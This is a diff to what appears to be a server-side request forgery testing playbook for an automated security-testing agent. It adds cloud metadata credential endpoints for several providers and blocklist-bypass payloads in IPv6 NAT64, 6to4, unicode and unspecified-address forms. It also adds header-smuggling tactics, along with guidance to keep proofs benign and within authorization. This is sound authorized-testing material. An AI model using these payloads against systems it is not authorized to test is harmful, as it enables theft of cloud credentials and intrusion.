@@ -91,12 +91,36 @@ credentials:
      - `http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token`
 4. **Microsoft Azure**:
    - Endpoint: `http://169.254.169.254/metadata/instance?api-version=2021-02-01`
-   - Required Header: `Metadata: true`
+   - Required Header: `Metadata: true` **and no `X-Forwarded-For`** — both conditions, or the request is refused
    - High-Value Paths:
      - `http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/`
+5. **Oracle OCI** — probe BOTH paths, in this order:
+   - `http://169.254.169.254/opc/v2/instance/` with `Authorization: Bearer Oracle` (the documented modern endpoint)
+   - `http://192.0.0.192/latest/` (legacy; disabled on migrated tenancies and answers 404)
+   - Probing only `192.0.0.192` reports a false negative on every modern OCI instance, and probing only
+     `169.254.169.254` misses un-migrated fleets. The 192.0.0.192 omission is exactly CVE-2026-67620 (Flowise).
+6. **Alibaba Cloud** — `http://100.100.100.200/latest/meta-data/instance-id`; hardened hosts require
+   `PUT /latest/api/token` with `X-aliyun-ecs-metadata-token-ttl-seconds`, then the token header on the GET.
+7. **DigitalOcean** — `http://169.254.169.254/metadata/v1/` (no auth); `/metadata/v1/user-data` often
+   contains cloud-init secrets.
+8. **AWS over IPv6** — `http://[fd00:ec2::254]/latest/meta-data/`; a deny-list that only greps for
+   `169.254` misses this entirely.
+
+### Step 1b: A 401 or 403 from metadata is a FINDING, not a negative
+On a hardened host the bare GET returns **401** (AWS IMDSv2 required), **403** (GCP without
+`Metadata-Flavor: Google`) or **400** (Azure without `Metadata: true`). Each of those proves the sink
+reached link-local and that the only missing piece is method or header control. Record it as a partial
+with the quoted status and message, then try to supply the header through the sink (JSON body reflection,
+redirect to a host you control that echoes headers, header-injecting upstream) before closing the line.
+If the sink forwards only the URL and never headers, GCP and Azure are **unreadable by construction** —
+that is the kill to record, not "not vulnerable".
 
 ### Step 2: Loopback & Internal Service Enumeration
-When cloud metadata is blocked or the host is bare-metal, probe internal services:
+When cloud metadata is blocked or the host is bare-metal, probe internal services. Prove reach with a
+**benign** internal read, never by dumping credentials: an `i-...` instance-id, a product banner, or
+`http://127.0.0.1:10255/pods` (read-only, no creds). One instance-id proves link-local reach without
+exfiltrating anything, and it keeps the finding inside the authorization boundary.
+
 
 - **Loopback HTTP**: `http://127.0.0.1/`, `http://localhost/`, `http://127.0.0.1:8080/`,
   `http://127.0.0.1:3000/`.
@@ -126,8 +150,21 @@ When a filter blocks standard IP addresses:
   - **Decimal Notation**: `http://2130706433/` (`127.0.0.1`) or `http://2852039166/` (`169.254.169.254`)
   - **Hexadecimal Notation**: `http://0x7f000001/` or `http://0xa9fea9fe/`
   - **Octal Notation**: `http://017700000001/` or `http://025177524776/`
-  - **IPv6 Mapped Format**: `http://[::ffff:127.0.0.1]/`
+  - **IPv6 Mapped Format**: `http://[::ffff:127.0.0.1]/`, `http://[::ffff:169.254.169.254]/`
+  - **IPv6 transition forms** (the 2026 bypass class): `http://[64:ff9b::a9fe:a9fe]/` (NAT64 of
+    169.254.169.254) and `http://[2002:a9fe:a9fe::]/` (6to4). GHSA-cqp8-fcvh-x7r3 (pydantic-ai) bypassed a
+    metadata blocklist with exactly IPv4-mapped, 6to4 and NAT64 wrappers, so a v4-only deny-list is the
+    finding to test.
+  - **Unspecified address**: `http://0.0.0.0/`, `http://[::]/`, `http://0/` — on Linux a local bind on
+    0.0.0.0 is reachable this way.
   - **Wildcard DNS / Rebinding**: `http://127.0.0.1.nip.io`
+  - **Enclosed alphanumerics**: `http://ⓛⓞⓒⓐⓛⓗⓞⓢⓣ/` and fullwidth digits `http://１２７.０.０.１/`
+    (NFKC folds both; a byte-comparing validator sees only non-ASCII)
+
+  The probe set is not "the encoding list" — it is **one probe per parser layer**: the validator's parser,
+  the resolver, and the connecting client. Three parsers, three chances to disagree. Send `0x7f000001` and
+  read which form the error echoes: the literal (string compare) or `127.0.0.1` (resolved compare) tells you
+  which layer you are attacking next.
 
 ### 2. HTTP Zonal Transmutation
 - When URL parameters inside JSON bodies are blocked by API firewalls:
@@ -253,7 +290,32 @@ When asset-creation events are disabled or restricted by account tier (e.g. unli
    - Report the finding as **Medium** severity: `Server-Side Request Forgery Filter Bypass in Webhook Destination Validation` (`CWE-918` / `CWE-20`).
    - Document the exact payload accepted, the lack of DNS resolution, and the persistence in the webhook store.
 
-## 6. Verification Checklist Before Reporting
+## 6. What No Longer Works (do not spend budget)
+
+These appeared in every SSRF wordlist and are now mostly dead. Keep them as *fingerprints*, not as
+payloads: a block on them tells you which version of the guard you are facing.
+
+- **A bare decimal/hex/octal IP against a modern validator.** `2130706433`, `0x7f000001`, `017700000001`
+  are refused by any validator that calls `inet_pton` on the parsed host. They still work against a
+  *string-matching* validator, which is why one probe (S2) stays in the ladder — but do not grind variants
+  after the first one is refused.
+- **`169.254.169.254/latest/meta-data/` as the opening probe.** IMDSv2 is the default on new AWS launches,
+  so this returns 401. Treat 401 as a partial finding and move to the token flow; do not record it as
+  "metadata blocked".
+- **`file://` against Java `HttpURLConnection` or OkHttp.** Neither implements it by default. Probe it anyway
+  on a JVM target, but do not assume a `file://` block means the sink is safe — the same sink may still do
+  `gopher://` if it delegates to a client that supports it.
+- **`http://localhost` as the only loopback probe.** `/etc/hosts` overrides, container DNS and IPv6 make
+  `localhost` unreliable; always pair it with `127.0.0.1`, `[::1]` and `0.0.0.0`.
+- **Reading `security-credentials` to "prove" SSRF.** That is credential exfiltration. `instance-id` proves
+  the same link-local reach and stays inside a read-once, proof-minimal boundary.
+- **Discarding error bodies.** The most common harness fault in this class: an "empty" 404 that actually
+  carried the provider marker or stack trace. Replay every negative with error bodies preserved
+  (`curl --fail-with-body`, or read the exception's response stream) before recording it.
+
+---
+
+## 7. Verification Checklist Before Reporting
 
 Before calling `create_vulnerability_report`, ensure your proof meets the highest evidentiary standard:
 
@@ -265,3 +327,10 @@ Before calling `create_vulnerability_report`, ensure your proof meets the highes
 - [ ] **HTTP Exchange IDs**: Attach Caido exchange IDs (`http_exchange_ids=[...]`).
 - [ ] **Evasion Methodology**: Document the exact bypass used (e.g. decimal IP, open redirect chain).
 - [ ] **CWE Tagging**: Set `cwe="CWE-918"`.
+- [ ] **Second-order reach**: if the sink is a saved destination (webhook, integration, import source),
+      prove delivery by observing a callback on a destination you control — a stored internal URL that never
+      fires is a validation bug at medium severity, not an SSRF at high.
+- [ ] **Header vs URL control stated explicitly**: say whether the sink forwards headers. It decides whether
+      GCP/Azure metadata was ever readable and therefore whether "no metadata" means blocked or unreachable.
+- [ ] **Family coverage noted**: if you proved loopback, state whether IPv6, 6to4 and NAT64 forms were also
+      refused. A v4-only guard is a bypass waiting to happen and belongs in the report's remediation.
